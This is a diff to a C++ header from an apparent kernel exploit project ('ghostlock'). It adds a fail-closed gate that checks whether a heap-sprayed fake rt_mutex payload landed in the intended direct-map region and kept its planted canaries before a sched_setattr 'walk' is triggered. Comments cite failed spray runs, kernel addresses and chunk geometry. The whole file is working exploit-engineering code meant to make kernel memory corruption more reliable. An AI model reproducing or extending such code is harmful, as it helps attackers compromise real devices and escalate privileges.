@@ -23,10 +23,12 @@
 #ifndef GHOSTLOCK_RACE_WALK_REPLAY_HPP
 #define GHOSTLOCK_RACE_WALK_REPLAY_HPP
 
+#include <cstddef>
 #include <cstdint>
 #include <cstdio>
 #include <cstring>
 
+#include "attack/write_guard.hpp"
 #include "memory/payload_builder.h"
 
 namespace ghostlock::walkreplay {
@@ -1256,6 +1258,333 @@ namespace ghostlock::walkreplay {
         /* pass11: the wake closure downgrades ONLY named findings; an unnamed
          * (unknown/null/unrecognized) word fails closed. */
         return !walk_finding_named(gv.why);
+    }
+
+    /* ---- pass13 (PREWALK-CANARY): the fail-closed pre-walk neighborhood
+     * gate ------------------------------------------------------------
+     * night-2 invited the sched_setattr walk onto a landing ~99 MB past
+     * img_end (page ffffff803e258000; DIAGNOSIS20/21 verdict=ok, then the
+     * trace died mid-walk) and night-1 burned four zerocheck rejects whose
+     * mismatched words were recycled-slab size fields (0x2040/0x2080/
+     * 0x20c0/0x2100) with no classification token on the abort. Every
+     * existing page-side gate inspects words INSIDE the owned window only;
+     * nothing named the landing REGION or the slot/neighborhood residue
+     * class before the invite. This layer adds exactly three classes, checked
+     * in spec-pinned order (first failure wins):
+     *   1. wrong_region    - pure VA arithmetic over the detected image span
+     *                        and the direct-map bound: the sprayed chunk must
+     *                        land ABOVE img_end + kCanaryMinImageGap and
+     *                        BELOW g_direct_map_end (winner family sits
+     *                        ~32 GiB above img_end; both observed-bad pages
+     *                        sit <=0.74 GiB above it - the 8 GiB threshold
+     *                        separates the classes with >4x/<10x margins).
+     *   2. slot_recycled   - the armed slot's 0x40-byte window (both chunk
+     *                        copies) must equal the rebuilt plant expectation
+     *                        {0, node_va, 0, 0, canary x4}; any word matching
+     *                        the night-1 recycled signature (even value in
+     *                        [0x2000, 0x2200]) names why=recycled-signature.
+     *   3. foreign_neighbor - the edge bands of BOTH chunk copies
+     *                        (chunk-local [0x000,0x100) and [0x7F00,0x8000),
+     *                        128 words, all outside the DIAGNOSIS11 §2.4
+     *                        stamp exclusions) must still carry our planted
+     *                        canaries: anything else is foreign content in
+     *                        the readable half around the owned window.
+     * Epistemology (same contract as DIAGNOSIS20/21 / DIAGNOSIS11 §2.4): with
+     * no kernel-read primitive (kTaskSideReaderAvailable stays false),
+     * "readable" means equality over the LOCAL plant image at gate time; the
+     * kernel-side neighborhood beyond the owned window is a documented blind
+     * spot, not papered over. Class 1 needs no readback at all.
+     * Allocation-free and syscall-free like the rest of this header: fixed
+     * scalars in, POD verdict out, snprintf-only stamp formatters. The glue
+     * (route/select_stack_route.cpp) supplies session/profile/kernel values;
+     * it runs OUTSIDE the consumer critical section, but the engine itself
+     * could move into one without change. */
+
+    enum class CanaryReason : int32_t {
+        WrongRegion = 0,
+        SlotRecycled = 1,
+        ForeignNeighbor = 2,
+    };
+
+    /* Minimum acceptable gap between img_end and the landing (8 GiB): >10x
+     * above the worst observed suspect (0.74 GiB), >4x below the best
+     * observed good landing (~32.3 GiB). */
+    inline constexpr std::uint64_t kCanaryMinImageGap = 0x2ULL << 32;
+
+    /* night-1 recycled signature: even slab size/freelist residue values
+     * where the plant expects zeros/pointers. Inclusive bounds per the plan;
+     * legitimate plant words are 0, >= 0xffffff80... or 0xCA66..., so no
+     * collision is possible. */
+    inline constexpr std::uint64_t kCanaryRecycledWordLo = 0x2000ULL;
+    inline constexpr std::uint64_t kCanaryRecycledWordHi = 0x2200ULL;
+
+    /* Neighborhood sample bands (chunk-local buffer offsets). Both sit clear
+     * of every DIAGNOSIS11 §2.4 exclusion ([0x100,0x118) ... [0x6800,0x6900))
+     * and of the slot/node areas under either landing delta, so their expected
+     * content is pure canary by construction (prewalk_canary_test pins this
+     * against the real builder output). */
+    inline constexpr std::size_t kCanaryBandHeadLo = 0x0000;
+    inline constexpr std::size_t kCanaryBandHeadHi = 0x0100;
+    inline constexpr std::size_t kCanaryBandTailLo = 0x7F00;
+    inline constexpr std::size_t kCanaryBandTailHi = 0x8000;
+
+    [[nodiscard]] inline constexpr const char *canary_reason_token(
+            CanaryReason reason) noexcept {
+        switch (reason) {
+            case CanaryReason::WrongRegion:
+                return "wrong_region";
+            case CanaryReason::SlotRecycled:
+                return "slot_recycled";
+            case CanaryReason::ForeignNeighbor:
+                return "foreign_neighbor";
+        }
+        return "wrong_region"; /* unreachable: every enumerator covered */
+    }
+
+    /* All canary inputs the route glue can supply at gate time (pure values +
+     * the local plant image pointer; nothing is owned or borrowed across the
+     * call). landed == heap.current.base; img_* == detected_image_span();
+     * direct_map_end == kernel::g_direct_map_end; plant_buf/len ==
+     * heap.skb_buffer + its allocation size; payload_delta == the active
+     * plant delta (fake_w0 - base - W0_OFF); slot_* describe the armed lock
+     * slot (attack::slot_geometry) and are ignored when !slot_armed
+     * (guard/spray mode has no armed slot). */
+    struct CanaryIn final {
+        std::uintptr_t landed = 0;
+        std::uintptr_t img_base = 0;
+        std::uintptr_t img_end = 0;
+        std::uintptr_t direct_map_end = 0;
+        const unsigned char *plant_buf = nullptr;
+        std::size_t plant_len = 0;
+        long long payload_delta = 0;
+        bool slot_armed = false;
+        std::uintptr_t page_base = 0;
+        std::uintptr_t slot_va = 0;
+        std::uintptr_t slot_node_va = 0;
+    };
+
+    struct CanaryVerdict final {
+        bool ok = false;
+        CanaryReason reason = CanaryReason::WrongRegion;
+        const char *why = "";      /* auxiliary detail token; "" when ok */
+        std::size_t off = 0;       /* buffer-global offset of the bad word
+                                    * (word classes); SIZE_MAX when the
+                                    * window is unrepresentable */
+        std::uint64_t want = 0;    /* expected word (word classes; 0 for
+                                    * region classes - the detail line
+                                    * carries the landmarks instead) */
+        std::uint64_t got = 0;     /* observed word / landing VA */
+    };
+
+    /* True for the night-1 recycled signature: an EVEN value in
+     * [kCanaryRecycledWordLo, kCanaryRecycledWordHi]. Odd values and
+     * out-of-range words are excluded to avoid false positives. */
+    [[nodiscard]] inline bool canary_word_recycled(std::uint64_t word) noexcept {
+        return (word & 1ULL) == 0ULL && word >= kCanaryRecycledWordLo &&
+               word <= kCanaryRecycledWordHi;
+    }
+
+    /* Native-endian 8-byte load (memcpy; same convention as the planter's
+     * span_store64 and the consumer's buffer reader - LE targets only). */
+    [[nodiscard]] inline std::uint64_t canary_load_word(const unsigned char *base,
+            std::size_t off) noexcept {
+        std::uint64_t v = 0;
+        std::memcpy(&v, base + off, sizeof(v));
+        return v;
+    }
+
+    /* Expected canary word at one chunk-local buffer offset under the active
+     * delta - the SAME mapping fill_plant_canaries used when planting
+     * (plant_page_off: (buf_off + delta) & kRtMutexChunkMask). */
+    [[nodiscard]] inline std::uint64_t canary_expect_word(
+            std::size_t buf_off, long long payload_delta) noexcept {
+        const std::uintptr_t page_off = static_cast<std::uintptr_t>(
+                (static_cast<long long>(buf_off) + payload_delta) &
+                static_cast<long long>(memory::kRtMutexChunkMask));
+        return memory::rt_mutex_canary(page_off);
+    }
+
+    /* The three checks, first failure wins. Returns the verdict; never
+     * touches anything outside CanaryIn. Fail-closed on every path that
+     * cannot produce a positive identification (missing buffer,
+     * unrepresentable window, degenerate span). */
+    [[nodiscard]] inline CanaryVerdict prewalk_canary(const CanaryIn &in) noexcept {
+        CanaryVerdict v{};
+        /* -- check 1: wrong_region (pure arithmetic; no reads) -- */
+        if (in.img_end <= in.img_base) {
+            v.reason = CanaryReason::WrongRegion;
+            v.why = "span-invalid";
+            v.got = in.landed;
+            return v;
+        }
+        if (in.landed == 0) {
+            v.reason = CanaryReason::WrongRegion;
+            v.why = "null-landing";
+            return v;
+        }
+        if (in.landed < in.img_base) {
+            v.reason = CanaryReason::WrongRegion;
+            v.why = "below-image";
+            v.got = in.landed;
+            return v;
+        }
+        if (in.landed < in.img_end + kCanaryMinImageGap) {
+            v.reason = CanaryReason::WrongRegion;
+            v.why = "image-adjacent-gap";
+            v.got = in.landed;
+            return v;
+        }
+        if (in.direct_map_end > in.img_end && in.landed >= in.direct_map_end) {
+            v.reason = CanaryReason::WrongRegion;
+            v.why = "above-direct-map";
+            v.got = in.landed;
+            return v;
+        }
+        /* -- check 2: slot_recycled (armed slot window, both copies) -- */
+        if (in.slot_armed) {
+            if (in.plant_buf == nullptr || in.plant_len == 0) {
+                v.reason = CanaryReason::SlotRecycled;
+                v.why = "buffer-absent";
+                v.off = static_cast<std::size_t>(-1);
+                return v;
+            }
+            const std::size_t local = memory::rt_mutex_plant_buf_off(
+                    in.slot_va, in.page_base, in.payload_delta);
+            /* The window must fit inside ONE chunk copy (the planter's own
+             * bounds contract: plant_rt_mutex refuses lock_off + 0x40 past
+             * the chunk) AND be representable in the supplied buffer. */
+            if (local + 0x40 > attack::kPayloadChunkSize ||
+                in.plant_len < attack::kPayloadChunks * attack::kPayloadChunkSize) {
+                v.reason = CanaryReason::SlotRecycled;
+                v.why = "window-unrepresentable";
+                v.off = static_cast<std::size_t>(-1);
+                return v;
+            }
+            /* Rebuilt from the build_rt_mutex_header field contract
+             * {wait_lock=0, rb_root.rb_node=node, rb_leftmost=0, owner=0} +
+             * the plant_rt_mutex canary tail (+0x20..+0x38). prewalk_canary_test
+             * pins these expectations against the REAL builder output, so the
+             * two formulas cannot drift silently. */
+            const std::uint64_t expect[8] = {
+                    0,
+                    in.slot_node_va,
+                    0,
+                    0,
+                    canary_expect_word(local + 0x20, in.payload_delta),
+                    canary_expect_word(local + 0x28, in.payload_delta),
+                    canary_expect_word(local + 0x30, in.payload_delta),
+                    canary_expect_word(local + 0x38, in.payload_delta),
+            };
+            for (std::size_t c = 0; c < attack::kPayloadChunks; c++) {
+                const std::size_t gbase =
+                        local + c * attack::kPayloadChunkSize;
+                for (std::size_t j = 0; j < 8; j++) {
+                    const std::size_t off = gbase + j * 8;
+                    const std::uint64_t got =
+                            canary_load_word(in.plant_buf, off);
+                    if (got != expect[j]) {
+                        v.reason = CanaryReason::SlotRecycled;
+                        v.why = canary_word_recycled(got)
+                                        ? "recycled-signature"
+                                        : "plant-mismatch";
+                        v.off = off;
+                        v.want = expect[j];
+                        v.got = got;
+                        return v;
+                    }
+                }
+            }
+        }
+        /* -- check 3: foreign_neighbor (edge bands, both copies) -- */
+        if (in.plant_buf == nullptr ||
+            in.plant_len < attack::kPayloadChunks * attack::kPayloadChunkSize) {
+            v.reason = CanaryReason::ForeignNeighbor;
+            v.why = "buffer-absent";
+            v.off = static_cast<std::size_t>(-1);
+            return v;
+        }
+        constexpr std::size_t kBands[2][2] = {
+                {kCanaryBandHeadLo, kCanaryBandHeadHi},
+                {kCanaryBandTailLo, kCanaryBandTailHi},
+        };
+        for (std::size_t c = 0; c < attack::kPayloadChunks; c++) {
+            for (const auto &band : kBands) {
+                for (std::size_t o = band[0]; o + 8 <= band[1]; o += 8) {
+                    const std::size_t off =
+                            c * attack::kPayloadChunkSize + o;
+                    const std::uint64_t want =
+                            canary_expect_word(o, in.payload_delta);
+                    const std::uint64_t got =
+                            canary_load_word(in.plant_buf, off);
+                    if (got != want) {
+                        v.reason = CanaryReason::ForeignNeighbor;
+                        v.why = "stamp-mismatch";
+                        v.off = off;
+                        v.want = want;
+                        v.got = got;
+                        return v;
+                    }
+                }
+            }
+        }
+        v.ok = true;
+        return v;
+    }
+
+    /* The mandated durable line (glue prints it via pr_info, which prefixes
+     * "[*] "):
+     *   CANARY verdict=bad reason=<token> landed=%016llx img_end=%016llx
+     *   CANARY verdict=ok  landed=%016llx img_end=%016llx
+     * Returns the length snprintf INTENDED to write (standard semantics; a
+     * too-small cap truncates in-buffer and NUL-terminates safely). */
+    inline constexpr std::size_t kCanaryStampCap = 128;
+
+    [[nodiscard]] inline std::size_t canary_stamp_line(char *out,
+            std::size_t cap, const CanaryVerdict &v, std::uintptr_t landed,
+            std::uintptr_t img_end) noexcept {
+        if (out == nullptr || cap == 0) return 0;
+        int n;
+        if (v.ok) {
+            n = snprintf(out, cap,
+                         "CANARY verdict=ok landed=%016llx img_end=%016llx",
+                         static_cast<unsigned long long>(landed),
+                         static_cast<unsigned long long>(img_end));
+        } else {
+            n = snprintf(out, cap,
+                         "CANARY verdict=bad reason=%s landed=%016llx "
+                         "img_end=%016llx",
+                         canary_reason_token(v.reason),
+                         static_cast<unsigned long long>(landed),
+                         static_cast<unsigned long long>(img_end));
+        }
+        return n < 0 ? 0 : static_cast<std::size_t>(n);
+    }
+
+    /* Auxiliary forensic line (glue prints it via pr_warning, "[-] " prefix):
+     * the landmark context + offending word for device analysis. Additive -
+     * it never replaces the mandated line. */
+    inline constexpr std::size_t kCanaryDetailCap = 320;
+
+    [[nodiscard]] inline std::size_t canary_detail_line(char *out,
+            std::size_t cap, const CanaryVerdict &v,
+            const CanaryIn &in) noexcept {
+        if (out == nullptr || cap == 0) return 0;
+        const int n = snprintf(out, cap,
+                               "CANARY detail reason=%s why=%s "
+                               "landed=%016llx img_base=%016zx img_end=%016zx "
+                               "min_gap_ok=%016llx direct_map_end=%016zx "
+                               "slot=%016zx off=%zu want=%016llx got=%016llx",
+                               canary_reason_token(v.reason),
+                               v.why != nullptr && v.why[0] != '\0' ? v.why
+                                                                    : "-",
+                               static_cast<unsigned long long>(in.landed),
+                               in.img_base, in.img_end,
+                               static_cast<unsigned long long>(
+                                       in.img_end + kCanaryMinImageGap),
+                               in.direct_map_end, in.slot_va, v.off,
+                               static_cast<unsigned long long>(v.want),
+                               static_cast<unsigned long long>(v.got));
+        return n < 0 ? 0 : static_cast<std::size_t>(n);
     }
 
 } // namespace ghostlock::walkreplay
